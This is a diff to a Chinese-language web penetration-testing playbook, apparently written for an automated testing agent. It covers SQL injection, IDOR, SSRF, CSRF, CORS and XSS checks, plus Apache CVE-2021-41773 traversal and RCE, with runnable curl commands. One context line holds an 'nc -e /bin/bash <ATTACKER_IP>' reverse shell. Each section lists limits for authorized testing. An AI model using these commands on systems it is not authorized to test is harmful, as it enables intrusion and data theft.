@@ -7,11 +7,11 @@
 ## SQL 注入 (SQL Injection) <a id="sqli-testing"></a>
 `[ExpeL Confidence: 3 | Hits: 2]`
 
-### 攻击面与指纹
+### 1. 攻击面与指纹
 - 接口包含动态查询或拼接参数（GET `?id=`, `?category=`, POST JSON/Form）；
 - 响应报错包含：`SQL syntax`, `mysql_fetch`, `pg_query`, `ORA-`, `Unclosed quotation mark`。
 
-### 探测与测试
+### 2. 探测与测试
 - 报错注入：触发类型转换或语法错误获取版本信息；
 - 布尔盲注：比对 `AND 1=1` 与 `AND 1=2` 的响应差异；
 - 延时注入：使用 `SLEEP(5)` 或 `pg_sleep(5)` 测定响应延迟。
@@ -24,10 +24,10 @@ curl -s "http://<TARGET_HOST>:<PORT>/api/items?id=1'" -H "Accept: application/js
 curl -s "http://<TARGET_HOST>:<PORT>/api/items?id=1%20AND%20extractvalue(1,concat(0x7e,version()))"
 ```
 
-### 验证判据
+### 3. 验证判据
 - 响应包含明确的数据库语法报错信息，或成功提取出数据库版本号。
 
-### 注意事项与限制
+### 4. 注意事项与限制
 - 仅允许使用只读查询（`SELECT`），严禁执行 `DROP`、`UPDATE`、`DELETE` 或任何破坏性操作。
 
 ---
@@ -35,11 +35,11 @@ curl -s "http://<TARGET_HOST>:<PORT>/api/items?id=1%20AND%20extractvalue(1,conca
 ## 对象级越权访问 (IDOR / BOLA) <a id="idor-bola"></a>
 `[ExpeL Confidence: 3 | Hits: 2]`
 
-### 攻击面与指纹
+### 1. 攻击面与指纹
 - RESTful 接口包含资源标识符（`/api/<RESOURCE>/<ID>` 或 `?user_id=<ID>`）；
 - 标识符为连续数字、自增 ID 或可枚举哈希。
 
-### 探测与测试
+### 2. 探测与测试
 1. 记录正常请求的报文结构；
 2. 移除 `Authorization`、`Cookie` 凭据重新发包；
 3. 替换为其他用户的资源 ID 发包。
@@ -49,10 +49,10 @@ curl -s "http://<TARGET_HOST>:<PORT>/api/items?id=1%20AND%20extractvalue(1,conca
 curl -s -i "http://<TARGET_HOST>:<PORT>/api/<RESOURCE>/<ID>" -H "Accept: application/json"
 ```
 
-### 验证判据
+### 3. 验证判据
 - 状态码返回 `HTTP 200 OK`，且响应体包含属于其他主体的私有业务数据（如 `order_id`, `email`, `user_id`）。
 
-### 注意事项与限制
+### 4. 注意事项与限制
 - 仅抽样 1~2 个样本证明越权存在即止，严禁大范围连续遍历。
 
 ---
@@ -60,10 +60,10 @@ curl -s -i "http://<TARGET_HOST>:<PORT>/api/<RESOURCE>/<ID>" -H "Accept: applica
 ## 服务端请求伪造 (SSRF) <a id="ssrf-testing"></a>
 `[ExpeL Confidence: 2 | Hits: 1]`
 
-### 攻击面与指纹
+### 1. 攻击面与指纹
 - 接口接收外部 URL、图片地址或 Webhook（如 `url=`, `webhook=`, `target=`）。
 
-### 探测与测试
+### 2. 探测与测试
 - 回环地址测试：`http://127.0.0.1:80`, `http://localhost`, `http://[::1]`；
 - 内网元数据探测：`http://169.254.169.254/latest/meta-data/`。
 
@@ -74,10 +74,10 @@ curl -s -X POST "http://<TARGET_HOST>:<PORT>/api/fetch" \
   -d '{"url": "http://127.0.0.1:80/admin"}'
 ```
 
-### 验证判据
+### 3. 验证判据
 - 响应包含本地管理界面回显或仅在内部监听的服务数据。
 
-### 注意事项与限制
+### 4. 注意事项与限制
 - 证明存在后立即停止，不得用于扫描内部未授权网络。
 
 ---
@@ -85,11 +85,11 @@ curl -s -X POST "http://<TARGET_HOST>:<PORT>/api/fetch" \
 ## Apache 路径穿越与代码执行 (CVE-2021-41773/42013) <a id="apache-traversal"></a>
 `[ExpeL Confidence: 3 | Hits: 2]`
 
-### 攻击面与指纹
+### 1. 攻击面与指纹
 - HTTP 响应头含 `Server: Apache/2.4.49` 或 `Apache/2.4.50`；
 - 配置了 Alias 别名目录（如 `/icons/` 或 `/cgi-bin/`）。
 
-### 探测与测试
+### 2. 探测与测试
 - Apache 2.4.49: 使用单重编码 `.%2e` 或 `%2e%2e` 绕过路径归一化；
 - Apache 2.4.50: 使用双重编码 `%%32%65%%32%65` 或 `%252e%252e`。
 
@@ -102,11 +102,11 @@ curl -s --path-as-is -d "echo Content-Type: text/plain; echo; id" \
   "http://<TARGET_HOST>:<PORT>/cgi-bin/.%2e/%2e%2e/%2e%2e/%2e%2e/bin/sh"
 ```
 
-### 验证判据
+### 3. 验证判据
 - 文件读取：响应匹配 `root:.*:0:0:`；
 - 命令执行：响应匹配 `uid=\d+\([^)]+\)\s+gid=\d+\([^)]+\)`。
 
-### 注意事项与限制
+### 4. 注意事项与限制
 - curl 必须显式携带 `--path-as-is`，否则客户端本地会先行规范化路径；
 - 仅允许执行只读命令（如 `id`, `whoami`）。
 
@@ -115,11 +115,11 @@ curl -s --path-as-is -d "echo Content-Type: text/plain; echo; id" \
 ## 响应头与多层编码隐写分析 <a id="header-discovery"></a>
 `[ExpeL Confidence: 2 | Hits: 1]`
 
-### 攻击面与指纹
+### 1. 攻击面与指纹
 - 响应头含自定义 Cookie（如 `Set-Cookie: URI=%2Fv%2F...`）或 `X-` 调试头；
 - HTML 源码中包含注释（`<!-- ... -->`）或样式隐藏（`display:none`）。
 
-### 探测与测试
+### 2. 探测与测试
 ```bash
 # 提取响应头 Cookie 与隐蔽路径
 curl -s -I "http://<TARGET_HOST>:<PORT>/" | grep -iE 'set-cookie|x-'
@@ -128,7 +128,7 @@ curl -s -I "http://<TARGET_HOST>:<PORT>/" | grep -iE 'set-cookie|x-'
 echo -n "<ENCODED_HEX>" | xxd -r -p | base64 -d
 ```
 
-### 验证判据
+### 3. 验证判据
 - 提取出可访问的有效子路径（如 `/v/<HASH>/`）或语义明文。
 
 ---
@@ -136,11 +136,11 @@ echo -n "<ENCODED_HEX>" | xxd -r -p | base64 -d
 ## 站点语义与非模板命名词根路径化 <a id="site-clues"></a>
 `[ExpeL Confidence: 3 | Hits: 1]`
 
-### 攻击面与指纹
+### 1. 攻击面与指纹
 - 静态首页存在默认 `index.html` 遮蔽目录列表，常规全小写小字典未命中深层入口；
 - HTML `<title>`、注释、`alt`/提示文本、非模板静态文件名（如特定语义前缀或长提示名）包含开发者/业务特征词。
 
-### 探测与测试
+### 2. 探测与测试
 ```bash
 # 提取词根后保留原大小写、去重并同时探测目录与文件形态（严禁无依据全部强转小写）
 for p in <TOKEN_ORIGINAL> <Token_Capitalized> <token_lower>; do
@@ -151,7 +151,7 @@ for p in <TOKEN_ORIGINAL> <Token_Capitalized> <token_lower>; do
 done
 ```
 
-### 验证判据
+### 3. 验证判据
 - 发现返回 `200`/`301`/`302`/`401`/`403` 的非 404 路径（若返回 `301`，需跟进 `Location` 确认指向的子目录或新页面）。
 
 ---
@@ -159,10 +159,10 @@ done
 ## 嵌套静态目录索引递归探测 <a id="recursive-index"></a>
 `[ExpeL Confidence: 3 | Hits: 1]`
 
-### 攻击面与指纹
+### 1. 攻击面与指纹
 - Web 目录返回简化 `Index of` 或逐级单个子目录链接，单层目录扫描难以穿透深层嵌套路径。
 
-### 探测与测试
+### 2. 探测与测试
 ```bash
 # 同域受限深度递归抓站，拉取后直接筛出非目录页面叶子文件
 timeout 45 wget -r -np -nH -l 10 -q --timeout=5 --tries=1 -P /tmp/crawl_out "http://<TARGET_HOST>:<PORT>/<SUBDIR>/"
@@ -170,7 +170,7 @@ find /tmp/crawl_out -type f ! -name "index.html*"
 ```
 - 若站点存在重定向或过滤规则，改用 Python 标准库 `urllib.request` 对同源 `<a href>` 做 BFS 队列遍历，直到定位非目录叶子文件。
 
-### 验证判据
+### 3. 验证判据
 - 发现深层子路径下的真实静态文件（配置、密钥哈希、备份归档等）。
 
 ---
@@ -303,3 +303,66 @@ nc -e /bin/bash <ATTACKER_IP> <LPORT>
 - 写入公钥前确保操作无损（使用 `>>` 追加，严禁 `>` 覆盖）。
 
 
+
+---
+
+## 客户端侧验证：XSS / CSRF / CORS <a id="xss-csrf-cors"></a>
+
+> 无浏览器环境也能做「HTTP 层可判定」的验证；本机不依赖 headless 浏览器即可给出确定性结论。
+
+### 1. 适用场景
+- 搜索框、留言、个人资料、错误页、JSONP/回调参数等把用户输入回显到 HTML；
+- 存在修改资料/转账/改密等状态变更接口，需判断是否有 CSRF 防护；
+- API 返回 `Access-Control-Allow-Origin`，需判断是否可跨域读取。
+
+### 2. 标准排查作业流 (SOP)
+
+```bash
+# 反射型 XSS：用唯一标记 + 探测字符集，确认「原样回显且未编码」
+P='aegis<x>"'"'"'z'
+curl -s -m 8 -G "http://<HOST>:<PORT>/search" --data-urlencode "q=$P" \
+  | grep -o "aegis.\{0,20\}" | head -5
+
+# 命中特征：< 与 > 原样出现（未变成 &lt; / &gt;），且落在 HTML 文本/属性/脚本上下文
+# 上下文判定：响应中标记附近是 <div>..</div>（文本）、value="..."（属性）、<script>...</script>（脚本）
+```
+
+```bash
+# 存储型 XSS：提交一次，再用「无 payload 的读取请求」确认持久化回显
+curl -s -m 8 -X POST "http://<HOST>:<PORT>/comment" -d "text=<b>aegis_mark</b>"
+curl -s -m 8 "http://<HOST>:<PORT>/comment/list" | grep -o "aegis_mark" | head -3
+# 二次请求仍返回未编码标记 = 存储型候选；随后用最小可执行 payload 复核（alert/console 标记）
+```
+
+```bash
+# CSRF：先取基线请求（含 Cookie/Token），再去掉 Token / 改 Referer 重放
+curl -s -i -m 8 -b /tmp/cookies.txt -X POST "http://<HOST>:<PORT>/profile/update" \
+  -d "email=aegis@example.com"
+# 变体：删除 CSRF token 字段、把 token 置空、改 Origin/Referer 为第三方域
+curl -s -o /dev/null -w '%{http_code}\n' -m 8 -b /tmp/cookies.txt -X POST \
+  "http://<HOST>:<PORT>/profile/update" -d "email=aegis2@example.com" \
+  -H 'Origin: http://evil.invalid' -H 'Referer: http://evil.invalid/'
+# 判定：无 token 仍 200/302 且资料实际变更 = CSRF 防护缺失
+```
+
+```bash
+# CORS：反射 Origin + 允许凭据 = 可跨域读取
+curl -s -i -m 8 "http://<HOST>:<PORT>/api/me" -H 'Origin: http://evil.invalid' \
+  | grep -Ei 'access-control-allow-(origin|credentials)'
+# 危险组合：
+#   Access-Control-Allow-Origin: http://evil.invalid
+#   Access-Control-Allow-Credentials: true
+# 再验证 null Origin 与子域后缀绕过：Origin: null / http://evil.<DOMAIN>
+```
+
+### 3. 验证判据
+- 反射型：payload 原样出现在响应中且位于可执行上下文，**并且**用最小可执行载荷（如 `<svg onload=...>`）复核仍有同样回显；
+- 存储型：二次读取仍原样回显；
+- CSRF：去掉 token/改 Origin 后状态变更接口仍成功，且变更可被后续查询证实；
+- CORS：`ACAO` 反射任意 Origin 且 `ACAC: true`。
+
+### 4. 注意事项与限制
+- 「页面出现 payload」≠ XSS，必须确认未被 HTML 编码且上下文可执行；
+- 无浏览器时不要声称「已弹窗」；结论写成「回显未编码 + 上下文可执行，具备 XSS 条件」并提供原始报文；
+- CSRF 验证只能用无害字段（如邮箱标记），严禁改密码/删数据；
+- CORS 只发 `GET/OPTIONS` 只读请求，禁止携带真实会话做写操作。
